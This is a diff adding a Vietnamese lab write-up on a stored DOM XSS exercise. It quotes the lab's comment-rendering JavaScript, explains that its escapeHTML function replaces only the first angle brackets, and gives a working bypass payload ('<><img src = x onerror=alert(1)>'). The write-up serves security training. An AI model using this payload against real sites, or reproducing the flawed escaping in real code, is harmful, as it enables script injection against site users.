@@ -408,3 +408,113 @@ Kết quả:
 ```
 ![alt text](images/image-39.png)
 ![alt text](images/image-40.png)
+
+## Bài 10: Stored DOM XSS
+![alt text](images/image-41.png)
+
+Bài lab minh họa lỗ hổng `stored DOM` trong chức năng `comment`. Khai thác và gọi chức năng `alert()`
+
+```
+HTTP/2 200 OK
+Content-Type: application/javascript; charset=utf-8
+Cache-Control: public, max-age=3600
+X-Frame-Options: SAMEORIGIN
+Content-Length: 2773
+
+function loadComments(postCommentPath) {
+    let xhr = new XMLHttpRequest();
+    xhr.onreadystatechange = function() {
+        if (this.readyState == 4 && this.status == 200) {
+            let comments = JSON.parse(this.responseText);
+            displayComments(comments);
+        }
+    };
+    xhr.open("GET", postCommentPath + window.location.search);
+    xhr.send();
+
+    function escapeHTML(html) {
+        return html.replace('<', '&lt;').replace('>', '&gt;');
+    }
+
+    function displayComments(comments) {
+        let userComments = document.getElementById("user-comments");
+
+        for (let i = 0; i < comments.length; ++i)
+        {
+            comment = comments[i];
+            let commentSection = document.createElement("section");
+            commentSection.setAttribute("class", "comment");
+
+            let firstPElement = document.createElement("p");
+
+            let avatarImgElement = document.createElement("img");
+            avatarImgElement.setAttribute("class", "avatar");
+            avatarImgElement.setAttribute("src", comment.avatar ? escapeHTML(comment.avatar) : "/resources/images/avatarDefault.svg");
+
+            if (comment.author) {
+                if (comment.website) {
+                    let websiteElement = document.createElement("a");
+                    websiteElement.setAttribute("id", "author");
+                    websiteElement.setAttribute("href", comment.website);
+                    firstPElement.appendChild(websiteElement)
+                }
+
+                let newInnerHtml = firstPElement.innerHTML + escapeHTML(comment.author)
+                firstPElement.innerHTML = newInnerHtml
+            }
+
+            if (comment.date) {
+                let dateObj = new Date(comment.date)
+                let month = '' + (dateObj.getMonth() + 1);
+                let day = '' + dateObj.getDate();
+                let year = dateObj.getFullYear();
+
+                if (month.length < 2)
+                    month = '0' + month;
+                if (day.length < 2)
+                    day = '0' + day;
+
+                dateStr = [day, month, year].join('-');
+
+                let newInnerHtml = firstPElement.innerHTML + " | " + dateStr
+                firstPElement.innerHTML = newInnerHtml
+            }
+
+            firstPElement.appendChild(avatarImgElement);
+
+            commentSection.appendChild(firstPElement);
+
+            if (comment.body) {
+                let commentBodyPElement = document.createElement("p");
+                commentBodyPElement.innerHTML = escapeHTML(comment.body);
+
+                commentSection.appendChild(commentBodyPElement);
+            }
+            commentSection.appendChild(document.createElement("p"));
+
+            userComments.appendChild(commentSection);
+        }
+    }
+};
+```
+
+Sử dụng Burp Suite, kiểm tra source JavaScript của trang web, ta thấy luồng hoạt động của nó giống như bài trước, chỉ khác là giờ nó không dùng hàm `eval()` nữa mà thay vào đó là `JSON.parse()`:
+
+Ngoài ra, có hàm `escapeHTML()`:
+```
+function escapeHTML(html) {
+    return html.replace('<', '&lt;').replace('>', '&gt;');
+}
+```
+Hàm này dùng đề ngăn chặn việc chèn HTML độc hại bằng cách replace `<`, `>` khiến cho trình duyệt sẽ hiển thị text thay vì chạy script.
+
+Tuy nhiên hàm `replace` chỉ replace first element mà nó match, nên để bypass, ta chỉ cần đặt cặp dấu ngoặc nhọn phía trước payload.
+
+```
+<><img src = x onerror=alert(1)>
+```
+
+- Kết quả:
+  
+![alt text](images/image-42.png)
+![alt text](images/image-43.png)
